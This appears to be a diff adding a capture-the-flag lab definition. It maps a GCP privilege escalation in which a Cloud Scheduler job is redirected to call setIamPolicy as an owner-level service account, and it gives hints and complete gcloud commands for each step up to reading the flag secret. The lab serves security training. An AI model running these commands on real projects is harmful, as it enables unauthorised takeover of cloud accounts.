@@ -1,0 +1,106 @@
+attackMap:
+  nodes:
+    - id: starting-principal
+      label: "Starting Service Account"
+      type: principal
+      subType: service-account
+      arn: "//iam.googleapis.com/projects/{project_id}/serviceAccounts/pl-prod-cs002-start@{project_id}.iam.gserviceaccount.com"
+      access:
+        type: assumed-breach-credentials
+      description: >
+        You have gained access to this principal's GCP credentials. This service account
+        holds no project-level roles of its own. However, it has been granted
+        `iam.serviceAccounts.actAs` on one other service account in the project (SA-scoped,
+        not visible in `gcloud projects get-iam-policy`) plus `cloudscheduler.jobs.get`
+        and `cloudscheduler.jobs.update` at the project level.
+
+    - id: victim-scheduler-job
+      label: "Victim Cloud Scheduler Job"
+      type: resource
+      subType: cloud-scheduler-job
+      arn: "//cloudscheduler.googleapis.com/projects/{project_id}/locations/{region}/jobs/pl-cs002-victim-job-{suffix}"
+      description: >
+        A pre-existing Cloud Scheduler job created by a legitimate workflow. It is configured
+        with `httpTarget.oauthToken.serviceAccountEmail` pointing to the privileged target
+        service account — meaning when it fires, the Cloud Scheduler service agent sends its
+        HTTP request authenticated AS target_sa. The job's current schedule is effectively
+        dormant (`0 0 1 1 *` — once per year), but its pre-configured oauthToken is the
+        vulnerability: the attacker only needs `cloudscheduler.jobs.update` (plus actAs) to
+        redirect it to an arbitrary googleapis.com endpoint.
+
+    - id: target-sa
+      label: "Privileged Service Account"
+      type: principal
+      subType: service-account
+      isAdmin: true
+      arn: "//iam.googleapis.com/projects/{project_id}/serviceAccounts/pl-prod-cs002-target@{project_id}.iam.gserviceaccount.com"
+      description: >
+        This service account holds `roles/owner` on the project. It was bound to the victim
+        Cloud Scheduler job's oauthToken by a legitimate workflow. The attacker leverages this
+        existing binding — they do not need to introduce a new actAs relationship, only exploit
+        the one the victim job already established — by updating the job's target URI.
+
+    - id: ctf-flag
+      label: "CTF Flag"
+      type: resource
+      subType: secret-manager-secret
+      isTarget: true
+      arn: "//secretmanager.googleapis.com/projects/{project_id}/secrets/pl-gcp-cloudscheduler-002-flag/versions/latest"
+      description: >
+        The CTF flag for this scenario. After the updated victim job fires and grants
+        starting_sa `roles/owner`, starting_sa reads this secret using its own newly-elevated
+        credentials.
+
+  edges:
+    - from: starting-principal
+      to: victim-scheduler-job
+      label: "cloudscheduler.jobs.{get,update} + iam.serviceAccounts.actAs"
+      description: >
+        The starting service account reads the victim job (`cloudscheduler.jobs.get`)
+        and updates its httpTarget (`cloudscheduler.jobs.update`). The actAs check is
+        enforced at update time because the job's oauthToken SA changes (or is confirmed
+        unchanged). The updated job's URI becomes
+        `cloudresourcemanager.googleapis.com/v1/projects/PROJECT_ID:setIamPolicy`
+        with a body granting starting_sa `roles/owner`.
+
+        This is the existing-actas variant: unlike gcp-cloudscheduler-001, the attacker
+        does not create a new resource. They exploit a job that already has target_sa's
+        identity pre-configured via oauthToken — the actAs relationship already exists in
+        the environment. The attacker only needs update permission to redirect the job's
+        destination.
+      hints:
+        - "Enumerate Cloud Scheduler jobs (cloudscheduler.jobs.list) and look at each job's httpTarget.oauthToken.serviceAccountEmail. If a job runs as a privileged SA and you have cloudscheduler.jobs.update on it, you can redirect it to any googleapis.com endpoint."
+        - "Use gcloud scheduler jobs describe JOB_NAME --location=REGION to read the current job configuration before updating. The update replaces only the fields you specify — keep the same oauthToken SA and update only the uri, http_method, and message_body."
+        - "After updating, force-run with gcloud scheduler jobs run JOB_NAME --location=REGION. The service agent will mint a token for the job's oauthToken SA and call your new setIamPolicy endpoint."
+      commands:
+        - description: "Read the victim job's current configuration"
+          command: "gcloud scheduler jobs describe pl-cs002-victim-job-{suffix} --location={region} --project={project_id} --impersonate-service-account=pl-prod-cs002-start@{project_id}.iam.gserviceaccount.com"
+        - description: "Update the victim job's httpTarget to call setIamPolicy as target_sa"
+          command: "gcloud scheduler jobs update http pl-cs002-victim-job-{suffix} --location={region} --uri='https://cloudresourcemanager.googleapis.com/v1/projects/{project_id}:setIamPolicy' --message-body-from-file=/tmp/setiam_body.json --http-method=POST --headers='Content-Type=application/json' --impersonate-service-account=pl-prod-cs002-start@{project_id}.iam.gserviceaccount.com --project={project_id}"
+        - description: "Force-trigger the updated job"
+          command: "gcloud scheduler jobs run pl-cs002-victim-job-{suffix} --location={region} --project={project_id} --impersonate-service-account=pl-prod-cs002-start@{project_id}.iam.gserviceaccount.com"
+
+    - from: victim-scheduler-job
+      to: target-sa
+      label: "Service agent mints token for target_sa → setIamPolicy"
+      description: >
+        The Cloud Scheduler service agent mints an OAuth token for target_sa (authorized
+        by its project-wide `roles/cloudscheduler.serviceAgent`) and sends the HTTP POST
+        to `setIamPolicy`. The request is processed as target_sa, which holds `roles/owner`
+        including `resourcemanager.projects.setIamPolicy`.
+      hints: []
+      commands: []
+
+    - from: target-sa
+      to: ctf-flag
+      label: "setIamPolicy grants starting_sa roles/owner; starting_sa reads flag"
+      description: >
+        The setIamPolicy call adds starting_sa to `roles/owner`. After IAM propagation,
+        starting_sa reads the CTF flag using its own bearer token.
+      hints:
+        - "After forcing the job to run, wait ~30-60s for the IAM binding to propagate. Then read the flag using gcloud with --impersonate-service-account=starting_sa."
+      commands:
+        - description: "Verify starting_sa now has roles/owner"
+          command: "gcloud projects get-iam-policy {project_id} --format=json | jq '.bindings[] | select(.role == \"roles/owner\")'"
+        - description: "Read the CTF flag using starting_sa's own (newly elevated) credentials"
+          command: "gcloud secrets versions access latest --secret=pl-gcp-cloudscheduler-002-flag --project={project_id} --impersonate-service-account=pl-prod-cs002-start@{project_id}.iam.gserviceaccount.com"
